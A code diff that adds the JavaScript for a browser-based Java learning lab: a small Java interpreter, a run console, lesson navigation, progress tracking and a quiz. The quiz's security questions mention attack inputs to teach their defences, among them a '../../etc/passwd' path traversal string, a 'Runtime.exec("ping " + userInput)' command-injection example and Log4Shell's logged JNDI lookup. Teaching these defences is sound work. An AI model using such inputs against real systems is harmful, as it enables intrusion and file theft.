+  if(d.ctorArgs&&d.type&&this.classes[d.type]){env[d.name]=this.construct(d.type,d.ctorArgs.map(EV));return;}
+  if(d.type&&this.classes[d.type]){env[d.name]=this.construct(d.type,[]);return;}
+  env[d.name]=(d.type==='string'||d.type==='String')?'':0;
+};
+PP.prototype.construct=function(cn,args){if(cn==='ArrayList'||cn==='vector'||cn==='List'||cn==='Vector')return [];if(cn==='string'||cn==='String')return args[0]!==undefined?ppStr(args[0]):'';var cd=this.classes[cn];if(!cd)throw new Error('unknown class '+cn);var obj={__cls:cn};for(var i=0;i<cd.fields.length;i++)obj[cd.fields[i].name]=cd.fields[i].init?this.eval(cd.fields[i].init,Object.create(null)):0;if(cd.ctor)this.runMethod(cd.ctor,obj,args);return obj;};
+PP.prototype.runMethod=function(fn,obj,args){var local=Object.create(null);for(var k in obj)if(k!=='__cls')local[k]=obj[k];local.__this=obj;for(var i=0;i<fn.params.length;i++)local[fn.params[i]]=args[i]!==undefined?args[i]:0;var r=this.execBlock(fn.body,local);for(var k2 in obj)if(k2!=='__cls'&&local[k2]!==undefined)obj[k2]=local[k2];return (r&&r.ret!==undefined)?r.ret:0;};
+function ptruthy(v){return !(v===0||v===false||v===null||v===undefined||v==='');}
+PP.prototype.scopeOf=function(name,env){var e=env;while(e){if(Object.prototype.hasOwnProperty.call(e,name))return e;e=Object.getPrototypeOf(e);}return env;};
+PP.prototype.lval=function(n,env){if(n.k==='id')return {c:this.scopeOf(n.name,env),k:n.name};if(n.k==='index'){var o=this.eval(n.o,env);return {c:o,k:this.eval(n.i,env)|0};}if(n.k==='member'){var o=this.eval(n.o,env);return {c:o,k:n.name};}throw new Error('invalid lvalue');};
+PP.prototype.eval=function(n,env){switch(n.k){
+  case 'num':return n.v;case 'str':return n.v;case 'bool':return n.v;
+  case 'initlist':return n.items.map(function(x){return this.eval(x,env);},this);
+  case 'id':{if(n.name==='this')return env.__this||0;var s=this.scopeOf(n.name,env);return Object.prototype.hasOwnProperty.call(s,n.name)?s[n.name]:0;}
+  case 'index':{var o=this.eval(n.o,env);var i=this.eval(n.i,env)|0;if(typeof o==='string')return o[i]||'';return (o&&o[i]!==undefined)?o[i]:0;}
+  case 'un':{var v=this.eval(n.e,env);if(n.op==='!')return ptruthy(v)?false:true;if(n.op==='-')return -pnum(v);if(n.op==='~')return ~pnum(v);return pnum(v);}
+  case 'tern':return ptruthy(this.eval(n.c,env))?this.eval(n.t,env):this.eval(n.e,env);
+  case 'pre':{var lv=this.lval(n.e,env);var nv=pnum(lv.c[lv.k])+(n.op==='++'?1:-1);lv.c[lv.k]=nv;return nv;}
+  case 'post':{var lv=this.lval(n.e,env);var old=pnum(lv.c[lv.k]);lv.c[lv.k]=old+(n.op==='++'?1:-1);return old;}
+  case 'assign':{var lv=this.lval(n.target,env);var val;if(n.op==='=')val=this.eval(n.val,env);else{var cur=lv.c[lv.k];var r=this.eval(n.val,env);switch(n.op){case '+=':val=(typeof cur==='string'?cur+ppStr(r):pnum(cur)+pnum(r));break;case '-=':val=pnum(cur)-pnum(r);break;case '*=':val=pnum(cur)*pnum(r);break;case '/=':val=pnum(r)===0?0:pnum(cur)/pnum(r);break;case '%=':val=pnum(cur)%pnum(r);break;case '|=':val=pnum(cur)|pnum(r);break;case '&=':val=pnum(cur)&pnum(r);break;case '^=':val=pnum(cur)^pnum(r);break;default:val=r;}}lv.c[lv.k]=val;return val;}
+  case 'bin':return this.bin(n,env);
+  case 'new':return this.construct(n.cls,n.args.map(function(x){return this.eval(x,env);},this));
+  case 'member':return this.member(n,env,null);
+  case 'call':return this.call(n,env);
+}throw new Error('eval? '+n.k);};
+function pnum(v){if(typeof v==='number')return v;if(typeof v==='boolean')return v?1:0;if(v===null||v===undefined)return 0;if(typeof v==='string'){var m=v.match(/^-?\d+(\.\d+)?/);return m?parseFloat(m[0]):0;}return 0;}
+function ppStr(v){if(v===null||v===undefined)return '';if(typeof v==='boolean')return v?'1':'0';if(typeof v==='number')return String(v);if(Array.isArray(v))return '['+v.map(ppStr).join(', ')+']';if(v&&v.__cls)return v.__cls+'{}';return String(v);}
+PP.prototype.bin=function(n,env){var op=n.op;if(op==='&&')return ptruthy(this.eval(n.l,env))?ptruthy(this.eval(n.r,env)):false;if(op==='||')return ptruthy(this.eval(n.l,env))?true:ptruthy(this.eval(n.r,env));
+  var a=this.eval(n.l,env),b=this.eval(n.r,env);
+  if(op==='+'&&(typeof a==='string'||typeof b==='string'))return ppStr(a)+ppStr(b);
+  switch(op){case '+':return pnum(a)+pnum(b);case '-':return pnum(a)-pnum(b);case '*':return pnum(a)*pnum(b);case '/':return pnum(b)===0?0:(Number.isInteger(a)&&Number.isInteger(b)?Math.trunc(pnum(a)/pnum(b)):pnum(a)/pnum(b));case '%':return pnum(a)%pnum(b);
+  case '==':return (typeof a==='string'||typeof b==='string')?ppStr(a)===ppStr(b):pnum(a)===pnum(b);case '!=':return (typeof a==='string'||typeof b==='string')?ppStr(a)!==ppStr(b):pnum(a)!==pnum(b);
+  case '<':return pnum(a)<pnum(b);case '>':return pnum(a)>pnum(b);case '<=':return pnum(a)<=pnum(b);case '>=':return pnum(a)>=pnum(b);
+  case '&':return pnum(a)&pnum(b);case '|':return pnum(a)|pnum(b);case '^':return pnum(a)^pnum(b);case '<<':return pnum(a)<<pnum(b);case '>>':return pnum(a)>>pnum(b);}throw new Error('bad op '+op);};
+PP.prototype.member=function(n,env,callArgs){var o=this.eval(n.o,env);var name=n.name;
+  if(callArgs!==null){ // method call
+    if(Array.isArray(o)){ if(name==='push_back'||name==='add'||name==='push'){o.push(callArgs[0]);return 0;} if(name==='size'||name==='length')return o.length; if(name==='at'||name==='get')return o[callArgs[0]|0]; if(name==='pop_back'){return o.pop();} }
+    if(typeof o==='string'){ if(name==='size'||name==='length')return o.length; if(name==='substr'||name==='substring')return callArgs[1]!==undefined?o.substr(callArgs[0],callArgs[1]):o.substr(callArgs[0]); if(name==='charAt')return o.charAt(callArgs[0]); if(name==='toUpperCase'||name==='upper')return o.toUpperCase(); if(name==='length')return o.length; }
+    if(o&&o.__cls){var cd=this.classes[o.__cls];if(cd&&cd.methods[name])return this.runMethod(cd.methods[name],o,callArgs);}
+    throw new Error('no method '+name+'()');
+  }
+  if(Array.isArray(o)){if(name==='size'||name==='length')return o.length;}
+  if(typeof o==='string'){if(name==='length'||name==='size')return o.length;}
+  if(o&&typeof o==='object')return o[name]!==undefined?o[name]:0;
+  return 0;
+};
+PP.prototype.call=function(n,env){
+  if(n.callee.k==='member'){var args=n.args.map(function(x){return this.eval(x,env);},this);return this.member(n.callee,env,args);}
+  var name=n.callee.k==='id'?n.callee.name:null;var args=n.args.map(function(x){return this.eval(x,env);},this);
+  if(this.funcs[name])return this.callFn(this.funcs[name],args,null);
+  if(PPBUILTIN[name])return PPBUILTIN[name](args,this);
+  throw new Error('unknown function '+name+'()');
+};
+PP.prototype.callFn=function(fn,args,thisObj){var local=Object.create(null);if(thisObj)local.__this=thisObj;for(var i=0;i<fn.params.length;i++)local[fn.params[i]]=args[i]!==undefined?args[i]:0;var r=this.execBlock(fn.body,local);return (r&&r.ret!==undefined)?r.ret:0;};
+var PPBUILTIN={
+  printf:function(a,I){var f=String(a[0]),ai=1;I.out+=f.replace(/%([.0-9]*)([difsxc%])/g,function(m,fl,t){if(t==='%')return '%';var v=a[ai++];if(t==='d'||t==='i')return String(Math.trunc(pnum(v)));if(t==='f')return pnum(v).toFixed(fl.indexOf('.')>=0?parseInt(fl.split('.')[1],10):6);if(t==='s')return ppStr(v);if(t==='c')return String.fromCharCode(pnum(v));if(t==='x')return (pnum(v)>>>0).toString(16);return m;});return 0;},
+  abs:function(a){return Math.abs(pnum(a[0]));},sqrt:function(a){return Math.sqrt(pnum(a[0]));},pow:function(a){return Math.pow(pnum(a[0]),pnum(a[1]));},
+  max:function(a){return Math.max(pnum(a[0]),pnum(a[1]));},min:function(a){return Math.min(pnum(a[0]),pnum(a[1]));},
+  to_string:function(a){return ppStr(a[0]);},stoi:function(a){return Math.trunc(pnum(a[0]));},
+  "System.out.println":function(){return 0;}
+};
+
+function esc(s){return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+function escA(s){return esc(s).replace(/"/g,'&quot;');}
+var KW=/\b(class|public|private|protected|static|final|abstract|void|int|long|double|float|boolean|char|byte|short|String|new|return|if|else|for|while|do|break|continue|import|package|extends|implements|interface|this|super|null|true|false|try|catch|finally|throw|throws|instanceof|switch|case|default|ArrayList|List|HashMap|Map|System|var|enum)\b/g;
+function hlWords(s){return esc(s).replace(KW,'<span class="tok-key">$1</span>');}
+function hl(code){var re=/(\/\/[^\n]*|\/\*[\s\S]*?\*\/)|(@[A-Za-z]+)|("(?:\\.|[^"\\])*"|'(?:\\.|[^'\\])*')|(\b\d+\.?\d*\b)/g;var out='',last=0,m;while((m=re.exec(code))){out+=hlWords(code.slice(last,m.index));if(m[1])out+='<span class="tok-com">'+esc(m[1])+'</span>';else if(m[2])out+='<span class="tok-pre">'+esc(m[2])+'</span>';else if(m[3])out+='<span class="tok-str">'+esc(m[3])+'</span>';else if(m[4])out+='<span class="tok-num">'+esc(m[4])+'</span>';last=re.lastIndex;}out+=hlWords(code.slice(last));return out;}
+function codeblock(code,title){return '<div class="codeblock"><div class="cbhead"><span class="t">'+(title||'java')+'</span><div class="spacer" style="flex:1"></div><button class="btn sm" onclick="sendToRunner(this)" data-code="'+escA(code)+'">► Run</button></div><pre>'+hl(code)+'</pre></div>';}
+function staticblock(code,title,label){return '<div class="codeblock"><div class="cbhead"><span class="t">'+(title||'java')+'</span><div class="spacer" style="flex:1"></div><span style="color:#c3a071;font-size:11px">'+(label||'illustrative')+'</span></div><pre>'+hl(code)+'</pre></div>';}
+function sendToRunner(btn){document.getElementById('jinput').value=btn.getAttribute('data-code');openTerm();runConsole();}
+function renderResult(r){var h='';if(r.out&&r.out.length)h+='<pre class="cout">'+esc(r.out)+'</pre>';if(r.error)h+='<div class="err">error: '+esc(r.error)+'</div>';if(!h)h='<div class="ok">(ran — no output. Use <code>System.out.println</code> to print.)</div>';return h;}
+function runConsole(){document.getElementById('result').innerHTML=renderResult(new PP().run(document.getElementById('jinput').value));}
+function openTerm(){document.getElementById('termpanel').classList.add('open');document.body.classList.add('term-open');if(window.innerWidth<=1100)document.getElementById('termbackdrop').classList.add('show');var i=document.getElementById('jinput');if(i)i.focus();}
+function closeTerm(){document.getElementById('termpanel').classList.remove('open');document.body.classList.remove('term-open');document.getElementById('termbackdrop').classList.remove('show');}
+var QUICK=[['println','System.out.println("Hello");'],['loop','int s=0; for(int i=1;i<=5;i++) s+=i; System.out.println(s);'],['list','ArrayList<Integer> l=new ArrayList<Integer>(); l.add(7); System.out.println(l.size());'],['class','class P{int x; int dbl(){return x*2;}} P p=new P(); p.x=7; System.out.println(p.dbl());'],['string','String s="hi"; System.out.println(s+" "+s.length());']];
+function renderQuick(){document.getElementById('quickref').innerHTML=QUICK.map(function(q){return '<span class="chip" onclick="document.getElementById(\'jinput\').value=this.getAttribute(\'data-c\');runConsole();" data-c="'+escA(q[1])+'"><b>'+esc(q[0])+'</b></span>';}).join('');}
+
+var CUR=0;
+function renderSide(){var el=document.getElementById('side');var h='';var part=null,mod=null;LESSONS.forEach(function(L,i){if(L.part!==part){part=L.part;h+='<div class="part">'+esc(part)+'</div>';mod=null;}if(L.module!==mod){mod=L.module;h+='<div class="mod">'+esc(mod)+'</div>';}var done=isDone(i)?' done':'';var active=i===CUR?' active':'';h+='<a class="lesson'+done+active+'" onclick="go('+i+')"><span class="tick"'+(L.ref?' style="border:0;font-size:12px"':'')+'>'+(L.ref?'📘':(isDone(i)?'✓':''))+'</span>'+esc(L.title)+'</a>';});el.innerHTML=h;}
+function renderLesson(){var L=LESSONS[CUR];var h='<div class="lesson-head"><div class="crumb">'+esc(L.part)+' · '+esc(L.module)+'</div><h1>'+esc(L.title)+'</h1></div><div class="lesson-body">'+L.body+'</div>';
+  if(L.exercise){var ex=L.exercise;h+='<div class="exercise"><h3>✎ Your turn</h3><p>'+ex.prompt+'</p><textarea id="exin" spellcheck="false">'+esc(ex.starter||'')+'</textarea><div class="row"><button class="btn primary sm" onclick="checkExercise()">Check answer</button><button class="btn sm" onclick="runExercise()">Just run it</button>'+(ex.hint?'<button class="btn sm" onclick="document.getElementById(\'hint\').classList.toggle(\'hidden\')">Hint</button>':'')+'<button class="btn sm" onclick="document.getElementById(\'exin\').value=this.getAttribute(\'data-s\');" data-s="'+escA(ex.solution)+'">Reveal solution</button><span class="verdict" id="exverdict"></span></div>'+(ex.hint?'<div id="hint" class="note hidden" style="margin-top:10px">'+ex.hint+'</div>':'')+'<div class="exout" id="exout"></div></div>';}
+  var isLast=CUR===LESSONS.length-1;var nextBtn=isLast?'':'<button class="btn" onclick="go('+(CUR+1)+')">Next →</button>';var navRight='';
+  if(L.ref||L.exercise||L.id==='quiz')navRight=nextBtn;else navRight=(isDone(CUR)?'<button class="btn" disabled>✓ Completed</button>':'<button class="btn primary" onclick="markRead()">Mark as done ✓</button>')+(nextBtn?' '+nextBtn:'');
+  h+='<div class="lesson-nav"><button class="btn" onclick="go('+(CUR-1)+')" '+(CUR===0?'disabled':'')+'>← Previous</button><div style="display:flex;gap:8px;align-items:center">'+navRight+'</div></div>';
+  document.getElementById('content').innerHTML=h;document.getElementById('content').scrollTop=0;if(L.onRender)L.onRender();}
+function go(i){if(i<0||i>=LESSONS.length)return;CUR=i;renderSide();renderLesson();if(window.innerWidth<=900)document.querySelector('nav.side').classList.remove('open');}
+function markRead(){setDone(CUR);renderLesson();}
+function norm(s){return (s||'').replace(/\s+$/,'');}
+function runExercise(){var r=new PP().run(document.getElementById('exin').value);document.getElementById('exout').textContent=(r.out||'')+(r.error?'\n[error] '+r.error:'')||'(no output)';}
+function checkExercise(){var ex=LESSONS[CUR].exercise,code=document.getElementById('exin').value;if(!code.trim())return;var got=new PP().run(code),want=new PP().run(ex.solution);document.getElementById('exout').textContent=(got.out||'')+(got.error?'\n[error] '+got.error:'')||'(no output)';var v=document.getElementById('exverdict');if(got.error){v.className='verdict no';v.textContent='✗ error — '+got.error;return;}if(norm(got.out)===norm(want.out)){v.className='verdict ok';v.textContent='✓ correct!';setDone(CUR);renderSide();updateProgress();}else{v.className='verdict no';v.textContent='✗ not quite — output doesn\'t match yet.';}}
+var doneSet=new Set();
+function loadDone(){try{doneSet=new Set(JSON.parse(localStorage.getItem('javalab_done')||'[]'));}catch(e){doneSet=new Set();}}
+function saveDone(){try{localStorage.setItem('javalab_done',JSON.stringify(Array.from(doneSet)));}catch(e){}}
+function isDone(i){return doneSet.has(LESSONS[i].id);}
+function setDone(i){doneSet.add(LESSONS[i].id);saveDone();updateProgress();renderSide();}
+function updateProgress(){var total=LESSONS.filter(function(l){return !l.ref;}).length;var p=Math.round(100*doneSet.size/Math.max(1,total));document.getElementById('progfill').style.width=p+'%';document.getElementById('progtxt').textContent=p+'%';}
+document.getElementById('themebtn').onclick=function(){var r=document.documentElement;var cur=r.getAttribute('data-theme');var next=cur==='dark'?'light':(cur==='light'?'dark':'dark');r.setAttribute('data-theme',next);try{localStorage.setItem('javalab_theme',next);}catch(e){}};
+try{var _t=localStorage.getItem('javalab_theme');if(_t)document.documentElement.setAttribute('data-theme',_t);}catch(e){}
+document.addEventListener('keydown',function(e){if((e.ctrlKey||e.metaKey)&&e.key==='Enter'){if(document.activeElement&&document.activeElement.id==='exin')checkExercise();else runConsole();}});
+
+var QUIZ=[
+ {s:"F",d:"Easy",q:"Which prints a line in Java?",o:["print()","System.out.println(...)","cout <<","echo"],c:"System.out.println(...)",e:"println writes a line to standard output."},
+ {s:"F",d:"Easy",q:"Java source must (traditionally) live inside a...",o:["function","class","module","package only"],c:"class",e:"Everything in Java is part of a class."},
+ {s:"F",d:"Easy",q:"Which declares an integer?",o:["var x","int x;","Integer = x","let x"],c:"int x;",e:"Java is statically typed: type then name."},
+ {s:"F",d:"Easy",q:"String concatenation uses...",o:[".","&","+","<<"],c:"+",e:"\"a\" + \"b\" gives \"ab\"."},
+ {s:"F",d:"Easy",q:"A dynamic, resizable list is...",o:["int[]","ArrayList","String","HashSet only"],c:"ArrayList",e:"Arrays are fixed-size; ArrayList grows with add()."},
+ {s:"F",d:"Medium",q:"'new Dog(\"Rex\")' does what?",o:["declares a class","creates (instantiates) a Dog object","imports Dog","prints Dog"],c:"creates (instantiates) a Dog object",e:"new allocates an object and runs its constructor."},
+ {s:"F",d:"Medium",q:"A constructor...",o:["returns void","has the class's name and initializes the object","is static","must be private"],c:"has the class's name and initializes the object",e:"It runs when an object is created."},
+ {s:"F",d:"Medium",q:"int[] a = {1,2,3}; a.length is...",o:["a method a.length()","the field 3","2","undefined"],c:"the field 3",e:"Arrays expose length as a field (no parentheses)."},
+ {s:"F",d:"Medium",q:"public vs private: private members are...",o:["global","visible only within the class","final","static"],c:"visible only within the class",e:"Encapsulation hides internal state."},
+ {s:"F",d:"Medium",q:"Integers are stored how, by default (int)?",o:["arbitrary precision","32-bit signed","64-bit always","unsigned"],c:"32-bit signed",e:"int is 32-bit; long is 64-bit; neither is unsigned in Java."},
+ {s:"F",d:"Hard",q:"Java is 'pass by'...",o:["reference","value (references are passed by value)","name","pointer"],c:"value (references are passed by value)",e:"The reference itself is copied; you can mutate the object but not reseat the caller's variable."},
+ {s:"F",d:"Hard",q:"Strings in Java are...",o:["mutable","immutable","char arrays you edit","pointers"],c:"immutable",e:"Every 'modification' creates a new String; use StringBuilder to build efficiently."},
+ {s:"F",d:"Hard",q:"The JVM runs...",o:["machine code directly","Java bytecode (.class), JIT-compiled at runtime","source files","assembly"],c:"Java bytecode (.class), JIT-compiled at runtime",e:"javac -> bytecode -> JVM interprets/JIT-compiles it. 'Write once, run anywhere'."},
+ {s:"F",d:"Impossible",q:"'==' on two String objects compares...",o:["contents","references (identity), not contents","lengths","hashcodes"],c:"references (identity), not contents",e:"Use .equals() for content comparison; == can be true for interned literals, misleading beginners."},
+ {s:"F",d:"Impossible",q:"Autoboxing a null Integer into an int causes...",o:["0","a NullPointerException","false","-1"],c:"a NullPointerException",e:"Unboxing null throws NPE — a classic subtle bug."},
+ {s:"S",d:"Easy",q:"Java is memory-safe, so it largely avoids...",o:["all bugs","C-style buffer overflows / use-after-free","logic errors","exceptions"],c:"C-style buffer overflows / use-after-free",e:"The JVM bounds-checks arrays and garbage-collects memory."},
+ {s:"S",d:"Easy",q:"The defense against SQL injection in Java is...",o:["Statement with string concat","PreparedStatement with bound parameters","toLowerCase","hashing"],c:"PreparedStatement with bound parameters",e:"Never concatenate input into SQL; bind with ? placeholders."},
+ {s:"S",d:"Easy",q:"Java's most infamous vulnerability class is insecure...",o:["serialization/deserialization","indentation","casting","printing"],c:"serialization/deserialization",e:"ObjectInputStream.readObject() on untrusted data can lead to RCE (gadget chains)."},
+ {s:"S",d:"Medium",q:"Log4Shell (CVE-2021-44228) was a ... vulnerability.",o:["buffer overflow","JNDI/log-injection leading to RCE","SQL injection","XSS"],c:"JNDI/log-injection leading to RCE",e:"Logging attacker strings triggered JNDI lookups that loaded remote code."},
+ {s:"S",d:"Medium",q:"XXE (XML External Entity) injection abuses...",o:["JSON parsers","XML parsers that resolve external entities","regex","threads"],c:"XML parsers that resolve external entities",e:"Disable DTDs/external entities; it enables file read and SSRF."},
+ {s:"S",d:"Medium",q:"Safely handling untrusted deserialization means...",o:["use readObject freely","avoid Java serialization; use JSON with allow-lists / validation","encrypt the stream","log it"],c:"avoid Java serialization; use JSON with allow-lists / validation",e:"Prefer data formats that don't instantiate arbitrary classes; filter with ObjectInputFilter."},
+ {s:"S",d:"Medium",q:"Path traversal (../../etc/passwd) in a file API is stopped by...",o:["lowercasing","canonicalizing the path and confining it to a base dir","trimming spaces","URL-encoding"],c:"canonicalizing the path and confining it to a base dir",e:"Use getCanonicalPath() and verify it starts with the allowed root."},
+ {s:"S",d:"Hard",q:"A deserialization 'gadget chain' is...",o:["a cryptographic hash","a sequence of existing classes whose readObject side effects chain into code execution","a thread pool","a GC pause"],c:"a sequence of existing classes whose readObject side effects chain into code execution",e:"Libraries on the classpath (e.g. Commons-Collections) provided the classic chains."},
+ {s:"S",d:"Hard",q:"Comparing a password hash with == or .equals() (non-constant-time) risks...",o:["nothing","a timing side-channel","a NPE","slow logins"],c:"a timing side-channel",e:"Use MessageDigest.isEqual() / constant-time comparison for secrets."},
+ {s:"S",d:"Impossible",q:"The Java Security Manager was deprecated, so sandboxing untrusted code now relies more on...",o:["nothing","OS/container isolation and not running untrusted code in-process","applets","finalizers"],c:"OS/container isolation and not running untrusted code in-process",e:"In-JVM sandboxing proved fragile; isolate at the process/container level."},
+ {s:"S",d:"Impossible",q:"Reflection (setAccessible(true)) is a security concern because it can...",o:["speed up code","bypass access control to reach private fields/methods","compile faster","shrink jars"],c:"bypass access control to reach private fields/methods",e:"It can defeat encapsulation; restrict it and validate inputs reaching reflective calls."},
+ {s:"F",d:"Easy",q:"How do you print a line in Java?",o:["print(x)","System.out.println(x)","echo x","cout << x"],c:"System.out.println(x)",e:"System.out.println writes a value followed by a newline."},
+ {s:"F",d:"Easy",q:"for (int x : arr) is...",o:["an infinite loop","the enhanced-for over each element","a switch","a lambda"],c:"the enhanced-for over each element",e:"It visits every element of the array/collection directly."},
+ {s:"F",d:"Medium",q:"To compare two String values you should use...",o:["==","\.equals()",">","&"],c:"\.equals()",e:"== compares references; .equals() compares contents."},
+ {s:"F",d:"Medium",q:"Accessing a[10] on a 5-element array in Java...",o:["corrupts memory","throws ArrayIndexOutOfBoundsException","returns 0","wraps around"],c:"throws ArrayIndexOutOfBoundsException",e:"The JVM bounds-checks every access — a clean exception, never memory corruption."},
+ {s:"F",d:"Hard",q:"A subclass uses which keyword to inherit from a superclass?",o:["implements","inherits","extends","super"],c:"extends",e:"class Dog extends Animal; interfaces use 'implements'."},
+ {s:"S",d:"Easy",q:"Why are buffer overflows essentially impossible in pure Java?",o:["the compiler is slow","the JVM is memory-safe (bounds-checked, GC, no raw pointers)","Java has no arrays","strings are short"],c:"the JVM is memory-safe (bounds-checked, GC, no raw pointers)",e:"Memory corruption bugs of C/C++ don't exist on the JVM; attacks move to injection/logic."},
+ {s:"S",d:"Medium",q:"The correct defense against SQL injection in JDBC is...",o:["escaping quotes by hand","a PreparedStatement with bound parameters","hiding the error page","a longer password"],c:"a PreparedStatement with bound parameters",e:"Parameterized queries keep input as data, never part of the query structure."},
+ {s:"S",d:"Medium",q:"Running Runtime.exec(\"ping \" + userInput) risks...",o:["a memory leak","command injection","a null pointer","type erasure"],c:"command injection",e:"The shell parses the whole string; use the ProcessBuilder array form plus an allow-list."},
+ {s:"S",d:"Hard",q:"Calling readObject() on attacker-controlled bytes can lead to...",o:["nothing","remote code execution via a gadget chain","a faster program","a compile error"],c:"remote code execution via a gadget chain",e:"Insecure deserialization reconstructs an object graph that can execute code; use allow-lists or avoid it."},
+ {s:"S",d:"Impossible",q:"Log4Shell (CVE-2021-44228) abused which mechanism?",o:["a stack overflow","JNDI lookup triggered by a logged \${...} string","a race condition","an integer overflow"],c:"JNDI lookup triggered by a logged \${...} string",e:"Logged attacker input triggered a JNDI/LDAP lookup that loaded a remote class — RCE from logging."}
+];
+var SECNAME={F:"Java Foundations",S:"Java Security"};
+var DCOLOR={Easy:"var(--good)",Medium:"var(--accent2)",Hard:"var(--warn)",Impossible:"var(--bad)"};
+var TIERS=[["F","Easy"],["F","Medium"],["F","Hard"],["F","Impossible"],["S","Easy"],["S","Medium"],["S","Hard"],["S","Impossible"]];
+var QSEQ=[],QI=0,QFIRST=0,QTRIED=false;
+function qshuffle(a){for(var i=a.length-1;i>0;i--){var j=Math.floor(Math.random()*(i+1));var t=a[i];a[i]=a[j];a[j]=t;}return a;}
+function buildQuizSeq(){QSEQ=[];TIERS.forEach(function(t){var g=QUIZ.filter(function(q){return q.s===t[0]&&q.d===t[1];});qshuffle(g);g.forEach(function(q){QSEQ.push(q);});});QI=0;QFIRST=0;}
+function renderQuizStep(){var host=document.getElementById("quizbox");if(!host)return;if(QI>=QSEQ.length){var pct=Math.round(100*QFIRST/QSEQ.length);host.innerHTML='<div class="note" style="text-align:center;font-size:16px"><div style="font-size:40px">\u2615</div><b>Complete — all '+QSEQ.length+' questions solved.</b><br>First-try correct: <b>'+QFIRST+' / '+QSEQ.length+' ('+pct+'%)</b><br><small style="color:var(--muted)">'+(pct>=80?"Excellent command of Java.":pct>=60?"Strong — review the few that tripped you.":"Good persistence — revisit the lessons.")+'</small><div style="margin-top:14px"><button class="btn primary" onclick="buildQuizSeq();renderQuizStep();">↺ Restart quiz</button></div></div>';setDone(CUR);renderSide();return;}
+  var q=QSEQ[QI];QTRIED=false;var opts=qshuffle(q.o.slice());var pct=Math.round(100*QI/QSEQ.length);
+  host.innerHTML='<div style="display:flex;align-items:center;gap:10px;margin-bottom:8px;flex-wrap:wrap"><small style="color:var(--muted);font-weight:700">Question '+(QI+1)+' of '+QSEQ.length+'</small><span class="chip" style="font-size:11px;border:1px solid '+DCOLOR[q.d]+';border-radius:20px;padding:3px 10px"><b style="color:'+DCOLOR[q.d]+'">'+SECNAME[q.s]+'</b> &middot; <span style="color:'+DCOLOR[q.d]+'">'+q.d+'</span></span></div><div class="progressbar" style="margin-bottom:18px"><span style="width:'+pct+'%"></span></div><div class="exercise"><div style="font-size:16px;font-weight:600;margin-bottom:14px">'+esc(q.q)+'</div><div id="qopts">'+opts.map(function(o){return '<button class="btn qopt" style="display:block;width:100%;text-align:left;margin:7px 0;padding:11px 14px" onclick="answerQuiz(this)" data-v="'+escA(o)+'">'+esc(o)+'</button>';}).join("")+'</div><div id="qfeedback" style="margin-top:12px;min-height:20px"></div><div id="qnext" style="margin-top:12px"></div></div>';}
+function answerQuiz(btn){var q=QSEQ[QI],chosen=btn.getAttribute("data-v"),fb=document.getElementById("qfeedback");if(chosen===q.c){btn.style.borderColor="var(--good)";btn.style.background="color-mix(in srgb,var(--good) 15%,transparent)";if(!QTRIED)QFIRST++;var bs=document.querySelectorAll("#qopts button");for(var i=0;i<bs.length;i++)bs[i].disabled=true;fb.innerHTML='<span class="verdict ok">✓ Correct'+(QTRIED?"":" — first try!")+'</span> '+esc(q.e);document.getElementById("qnext").innerHTML='<button class="btn primary" onclick="QI++;renderQuizStep();">'+(QI===QSEQ.length-1?"Finish ✓":"Next question →")+'</button>';}else{QTRIED=true;btn.style.borderColor="var(--bad)";btn.style.background="color-mix(in srgb,var(--bad) 12%,transparent)";btn.disabled=true;fb.innerHTML='<span class="verdict no">✗ Not quite — try another answer.</span>';}}
+
+var LESSONS=[
+/* ===== PART 1 — FOUNDATIONS ===== */
+{id:'intro',part:'Part 1 — Foundations',module:'Getting started',title:'System.out & variables',
+ body:`<p><b>Java</b> runs everywhere — Android apps, enterprise backends, big-data (Spark, Hadoop), payment systems. It compiles to bytecode that runs on the <b>JVM</b>, which makes it portable and, crucially, <b>memory-safe</b>: no raw pointers, no manual free, automatic garbage collection. That changes the whole security story (Part 7). This lab runs a real <b>Java interpreter</b> in your browser; the <code>class</code>/<code>main</code> boilerplate is optional.</p>
+ <p>Open the <b>Java Runner</b> and run:</p>`
+ +codeblock(`int x = 5;\nint y = 7;\nSystem.out.println("sum = " + (x + y));`)
+ +`<p><code>System.out.println</code> prints a line; <code>+</code> concatenates when either side is a <code>String</code>. (<code>print</code> omits the newline.)</p>
+ <div class="note"><b>Strongly, statically typed:</b> every variable declares a type and the compiler enforces it. Java 10+ allows <code>var</code> for local type inference, but the type is still fixed.</div>`,
+ exercise:{prompt:`Declare <code>int n = 42;</code> and print it with <code>System.out.println</code>.`,starter:`int n = 42;\n`,solution:`int n = 42;\nSystem.out.println(n);`,hint:`<code>System.out.println(n);</code>`}},
+
+{id:'types',part:'Part 1 — Foundations',module:'Getting started',title:'Types & String',
+ body:`<p>Primitives: <code>int</code>, <code>long</code>, <code>double</code>, <code>boolean</code>, <code>char</code>. Objects: <code>String</code>, and boxed types like <code>Integer</code>. <code>String</code> is <b>immutable</b> — operations return new strings.</p>`
+ +codeblock(`String name = "Ilyas";\nint year = 5;\nboolean active = true;\nSystem.out.println(name + " — year " + year + " — " + active);`)
+ +`<div class="note"><b>Immutability matters for security:</b> because a <code>String</code> can't be changed after creation, you can pass it around without worrying a callee will mutate it. (The flip side: sensitive data like passwords lives in <code>char[]</code> so you can zero it — a <code>String</code> lingers in memory until GC.)</div>`,
+ exercise:{prompt:`Make a <code>String greeting</code> that is <code>"Hi, "</code> + a name variable set to <code>"root"</code>, and print it.`,starter:`String name = "root";\n`,solution:`String name = "root";\nString greeting = "Hi, " + name;\nSystem.out.println(greeting);`,hint:`Concatenate with <code>+</code>.`}},
+
+{id:'operators',part:'Part 1 — Foundations',module:'Expressions',title:'Operators',
+ body:`<p>Arithmetic <code>+ - * / %</code>, comparison <code>== != &lt; &gt; &lt;= &gt;=</code>, logic <code>&amp;&amp; || !</code>, compound <code>+= -=</code>, increment <code>++ --</code>.</p>`
+ +codeblock(`int a = 17;\nSystem.out.println(a / 5 + " remainder " + a % 5);\na += 3;\nSystem.out.println(a);`)
+ +`<div class="note warn"><b>Integer division truncates:</b> <code>7 / 2</code> is <code>3</code>. Use <code>double</code> for fractions. Also: compare objects with <code>.equals()</code>, not <code>==</code> (which compares references).</div>`,
+ exercise:{prompt:`Compute <code>(4 + 6) * 2</code> and print it (20).`,starter:`System.out.println(`,solution:`System.out.println((4 + 6) * 2);`,hint:`<code>(4+6)*2</code>`}},
+
+{id:'bitwise',part:'Part 1 — Foundations',module:'Expressions',title:'Bitwise operators',
